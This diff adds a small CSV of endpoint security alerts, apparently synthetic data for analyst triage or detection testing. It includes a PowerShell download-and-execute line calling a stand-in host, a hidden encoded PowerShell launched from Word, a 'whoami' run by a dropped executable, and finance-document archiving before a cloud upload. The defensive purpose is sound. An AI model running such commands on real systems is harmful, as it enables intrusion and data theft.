@@ -1,0 +1,10 @@
+_time,alert_name,user,host,parent_process,process,file_path,command_line,destination,action
+2026-06-08T10:07:42,Admin tool execution,it.admin,SRV-APP-02,services.exe,psexec.exe,C:\Windows\System32\psexec.exe,psexec.exe \\SRV-APP-02 cmd.exe,,Allowed
+2026-06-08T11:03:08,Suspicious PowerShell,m.ali,WKST-032,winword.exe,powershell.exe,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -w hidden -enc SQBFAFgA...,cdn-invoice-update.example.com,Alerted
+2026-06-08T11:04:27,Office spawned script,m.ali,WKST-032,winword.exe,wscript.exe,C:\Windows\System32\wscript.exe,wscript.exe C:\Users\m.ali\AppData\Local\Temp\invoice.js,,Alerted
+2026-06-08T13:56:51,Browser download,a.hassan,LAP-144,chrome.exe,chrome.exe,C:\Program Files\Google\Chrome\Application\chrome.exe,chrome.exe --type=renderer,micros0ft-security-check.example.com,Allowed
+2026-06-08T15:03:19,Executable from Downloads,user117,LAP-117,chrome.exe,invoice_update.exe,C:\Users\user117\Downloads\invoice_update.exe,invoice_update.exe,198.51.100.27,Quarantined
+2026-06-08T15:04:10,Suspicious network process,user117,LAP-117,invoice_update.exe,cmd.exe,C:\Windows\System32\cmd.exe,cmd.exe /c whoami,198.51.100.27,Blocked
+2026-06-08T15:47:33,Suspicious PowerShell,r.yousef,WKST-088,chrome.exe,powershell.exe,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe IEX (New-Object Net.WebClient).DownloadString('https://cdn-update-check.example.com/a'),cdn-update-check.example.com,Alerted
+2026-06-08T18:02:12,Archive creation,l.nasser,LAP-205,explorer.exe,7z.exe,C:\Program Files\7-Zip\7z.exe,7z.exe a finance_docs.zip C:\Users\l.nasser\Documents\Finance,,Allowed
+2026-06-08T18:17:45,Large upload preparation,l.nasser,LAP-205,chrome.exe,chrome.exe,C:\Program Files\Google\Chrome\Application\chrome.exe,chrome.exe --profile-directory=Default,personal-cloud-storage.example.com,Allowed
